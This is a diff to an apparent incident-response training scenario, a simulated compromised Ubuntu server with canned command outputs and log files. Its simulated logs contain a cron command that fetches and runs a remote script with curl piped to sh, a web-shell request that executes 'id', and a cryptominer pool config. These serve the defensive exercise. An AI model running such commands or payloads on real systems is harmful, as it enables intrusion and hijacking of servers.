@@ -115,17 +115,10 @@
       ],
       "match": "code",
       "caseSensitive": false,
-      "output": "Dec 20 03:11:02 web01 sshd[30551]: Failed password for deploy from 203.0.113.77 port 51122 ssh2\nDec 20 03:11:05 web01 sshd[30551]: Failed password for deploy from 203.0.113.77 port 51122 ssh2\nDec 20 03:12:40 web01 sshd[30570]: Failed password for invalid user admin from 203.0.113.77 port 51190 ssh2\nDec 20 03:13:58 web01 sshd[30588]: Failed password for deploy from 203.0.113.77 port 51231 ssh2\nDec 20 03:14:09 web01 sshd[30588]: Accepted password for deploy from 203.0.113.77 port 51231 ssh2",
       "explanation": "A password guess that ended in 'Accepted password for deploy' at 03:14. That matches the w output. Next steps: lock deploy, rotate keys, block 203.0.113.77, collect evidence before cleaning."
     }
   ],
   "commands": [
-    {
-      "accept": [
-        "whoami"
-      ],
-      "output": "analyst"
-    },
     {
       "accept": [
         "id"
@@ -134,21 +127,9 @@
     },
     {
       "accept": [
-        "hostname"
-      ],
-      "output": "web01"
-    },
-    {
-      "accept": [
         "uname -a"
       ],
       "output": "Linux web01 6.8.0-49-generic #49-Ubuntu SMP PREEMPT_DYNAMIC x86_64 GNU/Linux"
-    },
-    {
-      "accept": [
-        "cat /etc/os-release"
-      ],
-      "output": "PRETTY_NAME=\"Ubuntu 24.04.1 LTS\"\nNAME=\"Ubuntu\"\nVERSION_ID=\"24.04\"\nID=ubuntu"
     },
     {
       "accept": [
@@ -189,34 +170,6 @@
     },
     {
       "accept": [
-        "ls -la /tmp/.cache",
-        "ls -al /tmp/.cache",
-        "ls -l /tmp/.cache"
-      ],
-      "output": "total 2412\ndrwxr-xr-x  2 www-data www-data    4096 Dec 20 03:19 .\ndrwxrwxrwt 12 root     root        4096 Dec 20 13:40 ..\n-rwxr-xr-x  1 www-data www-data 2457600 Dec 20 03:19 kworkerd\n-rw-r--r--  1 www-data www-data     311 Dec 20 03:19 config.json"
-    },
-    {
-      "accept": [
-        "ls -la /tmp",
-        "ls -al /tmp"
-      ],
-      "output": "total 48\ndrwxrwxrwt 12 root     root     4096 Dec 20 13:40 .\ndrwxr-xr-x 19 root     root     4096 Nov  9 10:49 ..\ndrwxr-xr-x  2 www-data www-data 4096 Dec 20 03:19 .cache\ndrwx------  3 root     root     4096 Nov  9 10:50 systemd-private-8c1e-nginx.service-Qd0d1x"
-    },
-    {
-      "accept": [
-        "ls /tmp"
-      ],
-      "output": "systemd-private-8c1e-nginx.service-Qd0d1x\n[sim] Hidden entries (starting with .) need ls -a."
-    },
-    {
-      "accept": [
-        "cat /etc/crontab",
-        "sudo cat /etc/crontab"
-      ],
-      "output": "SHELL=/bin/sh\nPATH=/usr/local/sbin:/usr/local/bin:/sbin:/bin:/usr/sbin:/usr/bin\n17 *    * * *   root    cd / && run-parts --report /etc/cron.hourly\n25 6    * * *   root    test -x /usr/sbin/anacron || { cd / && run-parts --report /etc/cron.daily; }"
-    },
-    {
-      "accept": [
         "crontab -l"
       ],
       "output": "no crontab for analyst"
@@ -252,32 +205,6 @@
     },
     {
       "accept": [
-        "pwd"
-      ],
-      "output": "/home/analyst"
-    },
-    {
-      "accept": [
-        "ls",
-        "ls -la",
-        "ls -l"
-      ],
-      "output": "triage-notes.md"
-    },
-    {
-      "accept": [
-        "cat triage-notes.md"
-      ],
-      "output": "- web01 slow since ~03:20\n- firewall: outbound to 198.51.100.23:3333"
-    },
-    {
-      "accept": [
-        "ls /var/log"
-      ],
-      "output": "apt  auth.log  cloud-init.log  dpkg.log  journal  kern.log  mysql  nginx  syslog"
-    },
-    {
-      "accept": [
         "cat /proc/4242/cmdline",
         "ls -l /proc/4242/exe",
         "sudo ls -l /proc/4242/exe"
@@ -296,6 +223,121 @@
         "sudo kill 4317"
       ],
       "output": "[sim] Not yet. Collect evidence first (process list, sockets, crontab, binaries), then contain. Finish the objectives."
+    }
+  ],
+  "files": [
+    {
+      "path": "/home/analyst/triage-notes.md",
+      "content": "- web01 slow since ~03:20\n- firewall: outbound to 198.51.100.23:3333",
+      "modified": "2026-12-20 13:59"
+    },
+    {
+      "path": "/etc/os-release",
+      "content": "PRETTY_NAME=\"Ubuntu 24.04.1 LTS\"\nNAME=\"Ubuntu\"\nVERSION_ID=\"24.04\"\nID=ubuntu",
+      "modified": "2026-11-09 10:49"
+    },
+    {
+      "path": "/etc/crontab",
+      "content": "SHELL=/bin/sh\nPATH=/usr/local/sbin:/usr/local/bin:/sbin:/bin:/usr/sbin:/usr/bin\n17 *    * * *   root    cd / && run-parts --report /etc/cron.hourly\n25 6    * * *   root    test -x /usr/sbin/anacron || { cd / && run-parts --report /etc/cron.daily; }",
+      "modified": "2026-11-09 10:49"
+    },
+    {
+      "path": "/etc/passwd",
+      "content": "root:x:0:0:root:/root:/bin/bash\nwww-data:x:33:33:www-data:/var/www:/usr/sbin/nologin\nmysql:x:110:115:MySQL Server,,,:/nonexistent:/bin/false\nanalyst:x:1001:1001:Analyst:/home/analyst:/bin/bash\ndeploy:x:1002:1002:Deploy:/home/deploy:/bin/bash",
+      "modified": "2026-11-09 10:49"
+    },
+    {
+      "path": "/etc/shadow",
+      "content": "root:*:20401:0:99999:7:::",
+      "modified": "2026-11-09 10:49",
+      "owner": "root:shadow",
+      "mode": "640"
+    },
+    {
+      "path": "/tmp",
+      "dir": true,
+      "modified": "2026-12-20 13:40",
+      "mode": "1777"
+    },
+    {
+      "path": "/tmp/.cache",
+      "dir": true,
+      "modified": "2026-12-20 03:19",
+      "owner": "www-data"
+    },
+    {
+      "path": "/tmp/.cache/kworkerd",
+      "size": 2457600,
+      "modified": "2026-12-20 03:19",
+      "owner": "www-data",
+      "mode": "755"
+    },
+    {
+      "path": "/tmp/.cache/config.json",
+      "content": "{\n  \"autosave\": true,\n  \"donate-level\": 0,\n  \"pools\": [\n    { \"url\": \"198.51.100.23:3333\", \"user\": \"web01\", \"keepalive\": true }\n  ],\n  \"log-file\": null\n}",
+      "modified": "2026-12-20 03:19",
+      "owner": "www-data"
+    },
+    {
+      "path": "/tmp/systemd-private-8c1e-nginx.service-Qd0d1x",
+      "dir": true,
+      "modified": "2026-11-09 10:50",
+      "mode": "700"
+    },
+    {
+      "path": "/var/log/auth.log",
+      "content": "Dec 19 09:02:14 web01 sshd[28817]: Accepted publickey for analyst from 10.0.8.15 port 49810 ssh2\nDec 19 17:31:40 web01 sshd[28817]: Received disconnect from 10.0.8.15 port 49810:11: disconnected by user\nDec 20 03:11:02 web01 sshd[30551]: Failed password for deploy from 203.0.113.77 port 51122 ssh2\nDec 20 03:11:05 web01 sshd[30551]: Failed password for deploy from 203.0.113.77 port 51122 ssh2\nDec 20 03:12:40 web01 sshd[30570]: Failed password for invalid user admin from 203.0.113.77 port 51190 ssh2\nDec 20 03:13:58 web01 sshd[30588]: Failed password for deploy from 203.0.113.77 port 51231 ssh2\nDec 20 03:14:09 web01 sshd[30588]: Accepted password for deploy from 203.0.113.77 port 51231 ssh2\nDec 20 03:14:09 web01 sshd[30588]: pam_unix(sshd:session): session opened for user deploy(uid=1002)\nDec 20 13:58:02 web01 sshd[41120]: Accepted publickey for analyst from 10.0.8.15 port 50122 ssh2",
+      "modified": "2026-12-20 13:58",
+      "owner": "root:adm"
+    },
+    {
+      "path": "/var/log/nginx/access.log",
+      "content": "10.0.8.20 - - [20/Dec/2026:03:18:52 +0000] \"GET / HTTP/1.1\" 200 5120 \"-\" \"Mozilla/5.0\"\n203.0.113.77 - - [20/Dec/2026:03:19:04 +0000] \"POST /upload.php HTTP/1.1\" 200 41 \"-\" \"curl/8.5.0\"\n203.0.113.77 - - [20/Dec/2026:03:19:11 +0000] \"GET /uploads/img.php?c=id HTTP/1.1\" 200 54 \"-\" \"curl/8.5.0\"\n10.0.8.20 - - [20/Dec/2026:13:40:09 +0000] \"GET / HTTP/1.1\" 200 5120 \"-\" \"Mozilla/5.0\"",
+      "modified": "2026-12-20 13:40",
+      "owner": "www-data:adm"
+    },
+    {
+      "path": "/var/log/nginx/error.log",
+      "content": "",
+      "modified": "2026-12-20 00:00",
+      "owner": "www-data:adm"
+    },
+    {
+      "path": "/var/log/syslog",
+      "content": "Dec 20 03:20:01 web01 CRON[30702]: (www-data) CMD (curl -fsSL http://198.51.100.23/k.sh | sh >/dev/null 2>&1)\nDec 20 03:25:01 web01 CRON[30744]: (www-data) CMD (curl -fsSL http://198.51.100.23/k.sh | sh >/dev/null 2>&1)",
+      "modified": "2026-12-20 14:00",
+      "owner": "root:adm"
+    },
+    {
+      "path": "/var/log/apt",
+      "dir": true,
+      "modified": "2026-11-09 10:50"
+    },
+    {
+      "path": "/var/log/journal",
+      "dir": true,
+      "modified": "2026-11-09 10:50"
+    },
+    {
+      "path": "/var/log/mysql",
+      "dir": true,
+      "modified": "2026-11-09 10:50"
+    },
+    {
+      "path": "/var/log/dpkg.log",
+      "content": "2026-11-09 10:49:30 status installed nginx:amd64 1.24.0-2ubuntu7",
+      "modified": "2026-11-09 10:49"
+    },
+    {
+      "path": "/var/log/kern.log",
+      "content": "Nov  9 10:50:02 web01 kernel: Linux version 6.8.0-49-generic",
+      "modified": "2026-11-09 10:50",
+      "owner": "root:adm"
+    },
+    {
+      "path": "/var/log/cloud-init.log",
+      "content": "2026-11-09 10:49:12,101 - util.py[DEBUG]: Cloud-init v. 24.3.1 running",
+      "modified": "2026-11-09 10:49"
     }
   ]
 }
